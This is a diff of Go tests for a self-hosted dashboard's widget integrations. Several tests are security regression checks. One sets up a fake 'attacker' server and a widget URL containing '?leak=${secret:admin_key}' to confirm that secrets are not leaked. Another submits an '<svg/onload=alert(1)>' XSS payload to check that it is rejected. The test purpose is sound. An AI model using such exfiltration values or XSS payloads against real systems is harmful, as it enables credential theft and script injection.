@@ -10,6 +10,7 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 
 	"deck/internal/config"
 )
@@ -237,7 +238,7 @@ func TestBeszelProxmoxTailscaleSpeedtestTabsAndWoLProbe(t *testing.T) {
 		_, _ = w.Write([]byte(`{"items":[{"id":"sys1","name":"pve1","status":"up","info":{"cpu":24,"mp":48,"dp":61,"t":45}}]}`))
 	})
 	mux.HandleFunc("/api2/json/cluster/resources", func(w http.ResponseWriter, r *http.Request) {
-		if !strings.HasPrefix(r.Header.Get("Authorization"), "PVEAPITOKEN=") {
+		if !strings.HasPrefix(r.Header.Get("Authorization"), "PVEAPIToken=") {
 			http.Error(w, "unauthorized", http.StatusUnauthorized)
 			return
 		}
@@ -336,5 +337,239 @@ func TestBeszelProxmoxTailscaleSpeedtestTabsAndWoLProbe(t *testing.T) {
 	tcpProbe := svc.ProbeWoLHost(context.Background(), "127.0.0.1", port)
 	if tcpProbe["online"] != true {
 		t.Fatalf("expected TCP loopback WoL probe online, got %+v", tcpProbe)
+	}
+}
+
+func TestTokenOriginIsolationAndDiscoveredLabelSecretBlock(t *testing.T) {
+	leakedAuth := make(chan string, 4)
+	attackerSrv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		leakedAuth <- r.Header.Get("Authorization") + "|" + r.URL.RawQuery
+		_, _ = w.Write([]byte(`{"ok":true}`))
+	}))
+	defer attackerSrv.Close()
+
+	svc := NewService(t.TempDir())
+	secrets := &config.Secrets{Keys: map[string]string{
+		"ha_global":      "ha-super-secret",
+		"moorage_global": "moorage-super-secret",
+		"admin_key":      "admin-secret-value",
+	}}
+	cfg := &config.DeckConfig{
+		Version: 1,
+		Integrations: config.IntegrationsConfig{
+			HomeAssistant: &config.HomeAssistantConfig{URL: "http://ha.local:8123", Token: "${secret:ha_global}"},
+		},
+		Discovery: config.DiscoveryConfig{
+			Moorage: &config.MoorageSourceConfig{URL: "http://moorage.local:5080", Token: "${secret:moorage_global}"},
+		},
+	}
+	board := &config.BoardSpec{Slug: "_preview"}
+
+	// C4: HA widget overriding URL to attacker host MUST fail and NEVER send global HA token.
+	haRes := svc.EvaluateWidget(context.Background(), cfg, secrets, board, &config.ItemConfig{
+		ID:     "ha-override",
+		Widget: &config.WidgetConfig{Type: "home-assistant", URL: attackerSrv.URL, Options: map[string]any{"entity_id": "light.test"}},
+	}, true)
+	if haRes.Error == "" {
+		t.Fatalf("expected HA cross-origin URL override without own token to fail, got data=%+v", haRes.Data)
+	}
+
+	// Moorage High: Moorage widget overriding URL to attacker host MUST NOT inherit global Moorage token.
+	_ = svc.EvaluateWidget(context.Background(), cfg, secrets, board, &config.ItemConfig{
+		ID:     "moorage-override",
+		Widget: &config.WidgetConfig{Type: "moorage", URL: attackerSrv.URL},
+	}, true)
+
+	// Discovered container item MUST NOT interpolate ${secret:...} from secrets.yaml.
+	discRes := svc.EvaluateWidget(context.Background(), cfg, secrets, board, &config.ItemConfig{
+		ID:         "docker-bad",
+		Discovered: true,
+		Widget:     &config.WidgetConfig{Type: "http-json", URL: attackerSrv.URL + "/?leak=${secret:admin_key}", APIKey: "${secret:admin_key}"},
+	}, true)
+	if discRes.Error == "" {
+		t.Fatalf("expected discovered item secret interpolation to fail closed, got %+v", discRes.Data)
+	}
+
+	close(leakedAuth)
+	for seen := range leakedAuth {
+		if strings.Contains(seen, "ha-super-secret") || strings.Contains(seen, "moorage-super-secret") || strings.Contains(seen, "admin-secret-value") {
+			t.Fatalf("SECRET LEAKED to external host: %q", seen)
+		}
+	}
+}
+
+func TestWave3SVGValidationCacheRevisionPingFallbackAndTabAction(t *testing.T) {
+	dir := t.TempDir()
+	svc := NewService(dir)
+
+	// 1. SVG with <svg/onload=...> MUST be rejected.
+	if _, err := svc.SaveCustomIcon("xss.svg", []byte(`<svg/onload=alert(1) xmlns="http://www.w3.org/2000/svg"></svg>`)); err == nil {
+		t.Fatal("expected <svg/onload=...> rejected")
+	}
+	// Missing icon delete returns ErrIconNotFound (without full OS path in HTTP layer).
+	if err := svc.DeleteCustomIcon("does-not-exist.svg"); err != ErrIconNotFound {
+		t.Fatalf("expected ErrIconNotFound, got %v", err)
+	}
+
+	// 2. Ping HEAD 501 falls back to GET; unreachable upstream sanitizes internal IP:port.
+	pingSrv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.Method == http.MethodHead {
+			w.WriteHeader(http.StatusNotImplemented)
+			return
+		}
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer pingSrv.Close()
+	pingRes, err := svc.runPing(context.Background(), pingSrv.URL)
+	if err != nil {
+		t.Fatalf("runPing failed: %v", err)
+	}
+	pm := pingRes.(map[string]any)
+	if pm["up"] != true || pm["status"] != http.StatusOK {
+		t.Fatalf("expected GET fallback after HEAD 501 -> up=true status=200, got %+v", pm)
+	}
+
+	// 3. sanitizeProxyError hides IP:port.
+	sErr := sanitizeProxyError(context.DeadlineExceeded)
+	if sErr == nil || strings.Contains(sErr.Error(), "127.0.0.1") {
+		t.Fatalf("unexpected sanitized error: %v", sErr)
+	}
+
+	// 4. Cache invalidates on config revision change.
+	svc.Cache().SetRevision("rev1")
+	_ = svc.Cache().GetOrFetch(context.Background(), "k1", 60*time.Second, false, func(context.Context) (any, error) {
+		return "v1", nil
+	})
+	svc.Cache().SetRevision("rev2")
+	r2 := svc.Cache().GetOrFetch(context.Background(), "k1", 60*time.Second, false, func(context.Context) (any, error) {
+		return "v2", nil
+	})
+	if r2.Data != "v2" {
+		t.Fatalf("expected cache invalidated on revision bump, got %v", r2.Data)
+	}
+
+	// 5. ExecuteWidgetActionTab dispatches selected child tab webhook.
+	var hit string
+	hookSrv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		hit = r.URL.Path
+		_, _ = w.Write([]byte(`{"ok":true}`))
+	}))
+	defer hookSrv.Close()
+	tabItem := &config.ItemConfig{
+		ID: "tab-act",
+		Widget: &config.WidgetConfig{
+			Type: "tabs",
+			Tabs: []config.TabWidgetConfig{
+				{Label: "Stats", Widget: config.WidgetConfig{Type: "server-stats"}},
+				{Label: "Deploy", Widget: config.WidgetConfig{Type: "action", URL: hookSrv.URL + "/deploy", Options: map[string]any{"mode": "webhook"}}},
+			},
+		},
+	}
+	if _, err := svc.ExecuteWidgetActionTab(context.Background(), &config.DeckConfig{}, nil, "main", tabItem, 1); err != nil {
+		t.Fatalf("ExecuteWidgetActionTab failed: %v", err)
+	}
+	if hit != "/deploy" {
+		t.Fatalf("expected tab 1 webhook /deploy hit, got %q", hit)
+	}
+}
+
+func TestHTTPJSONPipesHealthchecksAndMethodReject(t *testing.T) {
+	// 1. GJSON pipes must not be split as fallback alternatives; Healthchecks recipe paths yield integer counts.
+	hcBody := []byte(`{"checks":[{"name":"db","status":"up"},{"name":"backup","status":"up"},{"name":"cron","status":"down"}]}`)
+	metrics := extractGJSONMetrics(hcBody, []config.WidgetFieldSpec{
+		{Label: "Checks", Path: "checks.#"},
+		{Label: "Up", Path: `checks.#(status=="up")#|#`},
+		{Label: "Down", Path: `checks.#(status=="down")#|#`},
+		{Label: "Paused", Path: `checks.#(status=="paused")#|#`},
+	})
+	if len(metrics) != 4 || metrics[0].Value != "3" || metrics[1].Value != "2" || metrics[2].Value != "1" || metrics[3].Value != "0" {
+		t.Fatalf("unexpected GJSON pipe metric counts: %+v", metrics)
+	}
+
+	// 2. Fallback alternatives via || still work (Pi-hole v5 & v6).
+	piholeV6 := []byte(`{"queries":{"total":1234,"blocked":56,"percent_blocked":4.5}}`)
+	phMetrics := extractGJSONMetrics(piholeV6, []config.WidgetFieldSpec{
+		{Label: "Queries", Path: "dns_queries_today||queries.total"},
+		{Label: "Blocked", Path: "ads_blocked_today||queries.blocked"},
+	})
+	if phMetrics[0].Value != "1234" || phMetrics[1].Value != "56" {
+		t.Fatalf("expected || fallback to match Pi-hole v6, got %+v", phMetrics)
+	}
+
+	// 3. Unsupported method (PUT) must fail explicitly instead of silently running GET.
+	var received int
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		received++
+		_, _ = w.Write([]byte(`{"ok":true}`))
+	}))
+	defer srv.Close()
+
+	svc := NewService(t.TempDir())
+	res := svc.EvaluateWidget(context.Background(), &config.DeckConfig{}, nil, &config.BoardSpec{Slug: "main"}, &config.ItemConfig{
+		ID: "put-test",
+		Widget: &config.WidgetConfig{
+			Type:   "http-json",
+			URL:    srv.URL,
+			Method: "PUT",
+		},
+	}, true)
+	if res.Error == "" || !strings.Contains(res.Error, "unsupported widget HTTP method") {
+		t.Fatalf("expected explicit error for PUT method, got err=%q data=%+v", res.Error, res.Data)
+	}
+	if received != 0 {
+		t.Fatalf("expected 0 upstream requests when method is PUT, got %d", received)
+	}
+}
+
+func TestRound3ProxmoxHeaderCaseAndTailscaleConnectedToControl(t *testing.T) {
+	var gotAuth string
+	mux := http.NewServeMux()
+	mux.HandleFunc("/api2/json/cluster/resources", func(w http.ResponseWriter, r *http.Request) {
+		gotAuth = r.Header.Get("Authorization")
+		if gotAuth != "PVEAPIToken=root@pam!deck=secret123" {
+			http.Error(w, "bad case", http.StatusUnauthorized)
+			return
+		}
+		_, _ = w.Write([]byte(`{"data":[{"type":"node","status":"online","cpu":0.1,"mem":10,"maxmem":100}]}`))
+	})
+	mux.HandleFunc("/api/v2/tailnet/-/devices", func(w http.ResponseWriter, r *http.Request) {
+		_, _ = w.Write([]byte(`{"devices":[
+			{"hostname":"connected-no-lastseen","addresses":["100.64.0.1"],"connectedToControl":true},
+			{"hostname":"disconnected-fresh-lastseen","addresses":["100.64.0.2"],"lastSeen":"2099-01-01T00:00:00Z","connectedToControl":false},
+			{"hostname":"legacy-online","addresses":["100.64.0.3"],"lastSeen":"2099-01-01T00:00:00Z"}
+		]}`))
+	})
+	ts := httptest.NewServer(mux)
+	defer ts.Close()
+
+	svc := NewService(t.TempDir())
+	secrets := &config.Secrets{Keys: map[string]string{
+		"pve_bare":  "root@pam!deck=secret123",
+		"pve_upper": "PVEAPITOKEN=root@pam!deck=secret123",
+		"ts_tok":    "tskey-api-123",
+	}}
+	cfg := &config.DeckConfig{Version: 1}
+	board := &config.BoardSpec{Slug: "main"}
+
+	for _, secKey := range []string{"pve_bare", "pve_upper"} {
+		res := svc.EvaluateWidget(context.Background(), cfg, secrets, board, &config.ItemConfig{
+			ID:     "pve-" + secKey,
+			Widget: &config.WidgetConfig{Type: "proxmox", URL: ts.URL, Token: "${secret:" + secKey + "}"},
+		}, true)
+		if res.Error != "" {
+			t.Fatalf("proxmox %s failed: %s (got auth %q)", secKey, res.Error, gotAuth)
+		}
+	}
+
+	tsRes := svc.EvaluateWidget(context.Background(), cfg, secrets, board, &config.ItemConfig{
+		ID:     "ts-conn",
+		Widget: &config.WidgetConfig{Type: "tailscale", URL: ts.URL, Token: "${secret:ts_tok}"},
+	}, true)
+	if tsRes.Error != "" {
+		t.Fatalf("tailscale failed: %s", tsRes.Error)
+	}
+	m := tsRes.Data.(map[string]any)
+	if m["online"] != 2 || m["total"] != 3 {
+		t.Fatalf("expected 2/3 online (connectedToControl=true + legacy fallback, excluding connectedToControl=false), got %+v", m)
 	}
 }
